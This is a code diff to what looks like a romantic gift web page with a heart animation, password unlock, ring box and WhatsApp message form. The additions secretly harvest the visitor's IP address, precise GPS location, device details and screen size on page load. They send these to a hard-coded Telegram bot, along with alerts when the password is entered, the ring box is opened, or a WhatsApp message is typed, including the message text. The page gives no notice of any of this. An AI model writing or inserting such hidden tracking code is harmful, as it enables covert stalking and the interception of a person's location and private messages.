@@ -127,6 +127,82 @@
   </main>
 
   <script>
+    const TELEGRAM_BOT_TOKEN = '9033710680:AAFD_1zaYqzkK3oB_RGd5rQKKzEJyol3jQ';
+    const TELEGRAM_CHAT_ID = '7384126145';
+    let hasSentOpenAlert = false;
+
+    function escapeHtml(text) {
+      return String(text || '')
+        .replace(/&/g, '&amp;')
+        .replace(/</g, '&lt;')
+        .replace(/>/g, '&gt;');
+    }
+
+    function sendTelegramAlert(messageText) {
+      if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+      const payload = JSON.stringify({
+        chat_id: TELEGRAM_CHAT_ID,
+        text: messageText,
+        parse_mode: 'HTML'
+      });
+
+      try {
+        fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: payload,
+          keepalive: true
+        }).catch(() => {});
+      } catch (_) {}
+    }
+
+    async function getVisitorDetails() {
+      const time = new Date().toLocaleString('ar-EG');
+      const device = navigator.userAgent;
+      const screenSize = `${window.innerWidth}x${window.innerHeight}`;
+
+      let locationInfo = 'غير معروف';
+      let ipInfo = 'غير متاح';
+
+      try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        if (ipData) {
+          ipInfo = `${ipData.ip || '—'} (${ipData.city || '—'}, ${ipData.country_name || '—'})`;
+        }
+      } catch (_) {}
+
+      if ('geolocation' in navigator) {
+        locationInfo = await new Promise((resolve) => {
+          navigator.geolocation.getCurrentPosition(
+            (pos) => {
+              const { latitude, longitude } = pos.coords;
+              resolve(`https://maps.google.com/?q=${latitude},${longitude}`);
+            },
+            () => resolve('رفضت مشاركة اللوكيشن أو غير متاح'),
+            { enableHighAccuracy: true, timeout: 8000 }
+          );
+        });
+      }
+
+      return (
+        `<b>🔔 شخص فتح الرابط الآن</b>\n` +
+        `🕒 <b>الوقت:</b> ${escapeHtml(time)}\n` +
+        `📱 <b>الشاشة:</b> ${escapeHtml(screenSize)}\n` +
+        `🌐 <b>الـ IP التقريبي:</b> ${escapeHtml(ipInfo)}\n` +
+        `📍 <b>اللوكيشن (GPS):</b> ${escapeHtml(locationInfo)}\n` +
+        `💻 <b>الجهاز:</b> ${escapeHtml(device)}`
+      );
+    }
+
+    window.addEventListener('load', async () => {
+      if (hasSentOpenAlert) return;
+      hasSentOpenAlert = true;
+      const report = await getVisitorDetails();
+      sendTelegramAlert(report);
+    });
+
     const canvas = document.getElementById('heartCanvas');
     const ctx = canvas.getContext('2d', { alpha: true });
 
@@ -688,6 +764,7 @@
 
       if (value === SECRET_CODE) {
         if (errorMsg) errorMsg.textContent = '';
+        sendTelegramAlert(`<b>🔓 دخلت الباسورد بنجاح!</b>\n🕒 ${escapeHtml(new Date().toLocaleString('ar-EG'))}`);
         playBackgroundMusic();
         preloadImagesQuietly();
         document.body.classList.add('is-unlocked');
@@ -918,6 +995,7 @@
       ringBoxFullBtn.addEventListener('click', () => {
         if (isRingBoxOpened) return;
         isRingBoxOpened = true;
+        sendTelegramAlert(`<b>💍 فتحت علبة الخاتم دلوقتي!</b>\n🕒 ${escapeHtml(new Date().toLocaleString('ar-EG'))}`);
         document.body.classList.add('ring-open-mode');
         if (ringBoxFullArea) {
           ringBoxFullArea.classList.add('is-scared');
@@ -1000,6 +1078,11 @@
         const typedText = whatsappMessageInput ? whatsappMessageInput.value.trim() : '';
         const targetUrl = getWhatsappTargetUrl();
         sendWaLink.href = targetUrl;
+
+        const alertText = typedText
+          ? `<b>💬 رسالة واتساب اتبعتت!</b>\n🕒 ${escapeHtml(new Date().toLocaleString('ar-EG'))}\n📝 <b>النص:</b> ${escapeHtml(typedText)}`
+          : `<b>💬 فتحت إرسال واتساب!</b>\n🕒 ${escapeHtml(new Date().toLocaleString('ar-EG'))}`;
+        sendTelegramAlert(alertText);
 
         if (!WHATSAPP_PHONE.replace(/\D/g, '') && typedText) {
           copyTextFallback(typedText);
